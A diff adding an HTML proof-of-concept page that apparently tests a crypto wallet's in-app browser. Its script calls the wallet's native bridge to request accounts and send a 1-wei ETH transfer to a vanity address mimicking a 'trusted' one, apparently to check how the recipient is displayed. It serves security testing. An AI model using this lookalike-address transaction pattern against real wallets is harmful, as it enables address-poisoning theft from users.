@@ -1,0 +1,24 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc17 plain transfer</title></head>
+<body>
+<h3>poc17 — plain ETH transfer (address display)</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById('log').textContent += m + "\n"; };
+const A = "0xB849E24167c39F2e78c632E556ad5A7323721ff8";
+// vanity-style address: same 4 leading and 4 trailing chars as a "trusted" one
+const TO = "0x1111111111111111111111111111111111112222";
+let id = 1700;
+function send(method, params) {
+  const myId = ++id;
+  jsBridge.postEvmMessage(JSON.stringify({ id: myId, method, params }));
+  log(method + " id=" + myId);
+}
+(async () => {
+  log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+  send("eth_requestAccounts", []);
+  await new Promise(r => setTimeout(r, 1500));
+  send("eth_sendTransaction", [{ from: A, to: TO, value: "0x1" }]);
+})();
+</script>
+</body></html>
